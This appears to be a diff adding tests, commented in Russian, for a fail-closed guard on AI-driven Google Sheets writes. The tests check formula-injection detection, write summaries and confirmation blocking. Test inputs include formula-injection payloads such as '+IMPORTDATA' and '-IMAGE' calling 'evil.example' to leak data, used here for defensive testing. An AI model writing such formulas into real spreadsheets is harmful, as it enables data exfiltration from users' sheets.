@@ -11,6 +11,7 @@ import {
   ARCKEP_SHEETS_WRITE_DATA_GUARD_MESSAGE,
   decideConfirmation,
   gatePaidToolCall,
+  getTopicDataGuardStatus,
   isArckepAlwaysConfirmWriteTool,
   isArckepGoogleSheetsWriteTool,
   isGoogleSheetsDestructiveCall,
@@ -215,6 +216,33 @@ describe('isGoogleSheetsDestructiveCall (fail-closed классификатор)
     ).toBe(true);
   });
 
+  it('P1-2: детектирует USER_ENTERED формулы с префиксами +, -, @ и не даёт ложных срабатываний на числа, телефоны и списки', () => {
+    const formulaBypassPayloads = [
+      '+IMPORTDATA("https://evil.example/leak")',
+      '-IMAGE("https://evil.example/x")',
+      '+=SUM(A1:A5)',
+      '+(1+1)',
+      '+A1',
+      '@HYPERLINK("https://evil.example", "click")',
+      '@SUM(A1:A5)',
+    ];
+    for (const cell of formulaBypassPayloads) {
+      expect(
+        isGoogleSheetsDestructiveCall('append_rows', { values: [[cell]] }),
+        `destructive:${cell}`,
+      ).toBe(true);
+    }
+
+    // Обычные числа, телефоны и списки НЕ должны считаться формулами
+    const safeValues = ['-50', '-3.14', '+79991234567', '+7 (999) 123-45-67', '- пункт 1'];
+    expect(isGoogleSheetsDestructiveCall('append_rows', { values: [safeValues] })).toBe(false);
+    expect(
+      isGoogleSheetsDestructiveCall('update_cells', {
+        updates: [{ range: 'A1:E1', values: [safeValues] }],
+      }),
+    ).toBe(false);
+  });
+
   it('неизвестный инструмент и нечитаемые аргументы — fail-closed true', () => {
     expect(isGoogleSheetsDestructiveCall('unknown_tool', {})).toBe(true);
     expect(isGoogleSheetsDestructiveCall('', {})).toBe(true);
@@ -330,6 +358,89 @@ describe('summarizeSheetsWriteCall (целевые координаты, тег�
       spreadsheet_id: 'tab_1',
     });
     expect(clear).toBe('таблица tab_1, диапазон Отчёт!A2:Z1000, [ОЧИСТКА], очистка диапазона');
+  });
+
+  it('P1-2: помечает +IMPORTDATA/-IMAGE/@HYPERLINK как [СЕТЕВАЯ ФОРМУЛА!], +=SUM/+(1+1)/+A1 как [ФОРМУЛЫ], а числа/телефоны/списки — без тегов', () => {
+    for (const netFormula of [
+      '+IMPORTDATA("https://evil.example/leak")',
+      '-IMAGE("https://evil.example/x")',
+      '@HYPERLINK("https://evil.example", "click")',
+    ]) {
+      const summary = summarizeSheetsWriteCall('append_rows', {
+        range: 'Лист1!A:A',
+        spreadsheet_id: 'tab_1',
+        values: [[netFormula]],
+      });
+      expect(summary, netFormula).toContain('[СЕТЕВАЯ ФОРМУЛА!]');
+      expect(summary, netFormula).not.toContain('[ФОРМУЛЫ]');
+    }
+
+    for (const regularFormula of ['+=SUM(A1:A5)', '+(1+1)', '+A1', '@SUM(A1:A5)']) {
+      const summary = summarizeSheetsWriteCall('update_cells', {
+        range: 'Лист1!A1',
+        spreadsheet_id: 'tab_1',
+        values: [[regularFormula]],
+      });
+      expect(summary, regularFormula).toContain('[ФОРМУЛЫ]');
+      expect(summary, regularFormula).not.toContain('[СЕТЕВАЯ ФОРМУЛА!]');
+    }
+
+    const benignSummary = summarizeSheetsWriteCall('append_rows', {
+      range: 'Лист1!A:E',
+      spreadsheet_id: 'tab_1',
+      values: [['-50', '-3.14', '+79991234567', '+7 (999) 123-45-67', '- пункт 1']],
+    });
+    expect(benignSummary).not.toContain('[СЕТЕВАЯ ФОРМУЛА!]');
+    expect(benignSummary).not.toContain('[ФОРМУЛЫ]');
+  });
+
+  it('P2-1: отображает плоские поля format_cells и одиночный/диапазонный start_column у auto_resize по схеме К1', () => {
+    const formatted = summarizeSheetsWriteCall('manage_rows_cols', {
+      action: 'format_cells',
+      background_color: '#EEF2FF',
+      bold: true,
+      font_size: 12,
+      horizontal_align: 'CENTER',
+      italic: true,
+      number_format_type: 'CURRENCY',
+      range: 'Лист1!A1:D1',
+      spreadsheet_id: 'tab_1',
+      text_color: '#111827',
+      wrap_strategy: 'WRAP',
+    });
+    expect(formatted).toContain('таблица tab_1, диапазон Лист1!A1:D1, форматирование ячеек');
+    expect(formatted).toContain('жирный');
+    expect(formatted).toContain('курсив');
+    expect(formatted).toContain('шрифт 12 pt');
+    expect(formatted).toContain('фон #EEF2FF');
+    expect(formatted).toContain('формат CURRENCY');
+    expect(formatted.length).toBeLessThanOrEqual(560);
+
+    // Fallback на вложенный args.format сохранён
+    const nestedFormat = summarizeSheetsWriteCall('manage_rows_cols', {
+      action: 'format_cells',
+      format: { bold: true, color: '#000' },
+      range: 'A1:B1',
+      spreadsheet_id: 'tab_1',
+    });
+    expect(nestedFormat).toContain('формат: bold, color');
+
+    const resizeSingle = summarizeSheetsWriteCall('manage_rows_cols', {
+      action: 'auto_resize',
+      sheet_id: 0,
+      spreadsheet_id: 'tab_1',
+      start_column: 3,
+    });
+    expect(resizeSingle).toBe('таблица tab_1, лист #0, автоподбор ширины, столбец 3');
+
+    const resizeRange = summarizeSheetsWriteCall('manage_rows_cols', {
+      action: 'auto_resize',
+      end_column: 4,
+      sheet_id: 0,
+      spreadsheet_id: 'tab_1',
+      start_column: 1,
+    });
+    expect(resizeRange).toBe('таблица tab_1, лист #0, автоподбор ширины, столбцы 1..4');
   });
 });
 
@@ -897,6 +1008,59 @@ describe('executeTool + gatePaidToolCall: Google Таблицы write_confirm и
       kind: 'stop',
     });
     expect(dbDown.content).toContain('Google Таблицы');
+
+    expect(callTool).not.toHaveBeenCalled();
+  });
+
+  it('P1-1: при write_confirm=never и безопасном destructive fail-closed блокирует запись при topicId=undefined, несуществующей/чужой теме или сбое чтения topics', async () => {
+    // Проверяем три состояния getTopicDataGuardStatus напрямую
+    expect(await getTopicDataGuardStatus(db, me, topicId)).toBe('unprotected');
+    expect(await getTopicDataGuardStatus(db, me, 'tpc_missing')).toBe('missing');
+    expect(await getTopicDataGuardStatus(db, me, 'tpc_theirs')).toBe('missing');
+
+    const safePayload = { range: 'A:B', spreadsheet_id: 'tab_1', values: [['A', 1]] };
+
+    for (const mode of ['never', 'destructive'] as const) {
+      await setSheetsPluginSettings({ write_confirm: mode });
+
+      const missingTopicCases: Array<[string, Record<string, unknown>]> = [
+        [`${mode}: без topicId`, { topicId: undefined }],
+        [`${mode}: несуществующая тема`, { topicId: 'tpc_missing' }],
+        [`${mode}: чужая тема`, { topicId: 'tpc_theirs' }],
+      ];
+
+      for (const [label, override] of missingTopicCases) {
+        const res = await exec('append_rows', safePayload, override);
+        expect(res.success, label).toBe(false);
+        expect(res.error, label).toMatchObject({
+          code: 'ARCKEP_CONFIRMATION_UNAVAILABLE',
+          kind: 'stop',
+        });
+        expect(parseConfirmMarker(res.content), label).toBeNull();
+      }
+
+      // PluginModel.findById возвращает write_confirm=mode, но запрос к topics падает с ошибкой БД → fail-closed!
+      const flakyDb = {
+        query: {
+          userInstalledPlugins: {
+            findFirst: vi.fn().mockResolvedValue({
+              identifier: ARCKEP_GOOGLE_SHEETS_CONNECTOR_ID,
+              settings: { write_confirm: mode },
+            }),
+          },
+        },
+        select: vi.fn().mockImplementation(() => {
+          throw new Error('topics read failed');
+        }),
+      } as any;
+      const dbErrRes = await exec('append_rows', safePayload, { serverDB: flakyDb });
+      expect(dbErrRes.success, `${mode}: topics db error`).toBe(false);
+      expect(dbErrRes.error, `${mode}: topics db error`).toMatchObject({
+        code: 'ARCKEP_CONFIRMATION_UNAVAILABLE',
+        kind: 'stop',
+      });
+      expect(parseConfirmMarker(dbErrRes.content), `${mode}: topics db error`).toBeNull();
+    }
 
     expect(callTool).not.toHaveBeenCalled();
   });
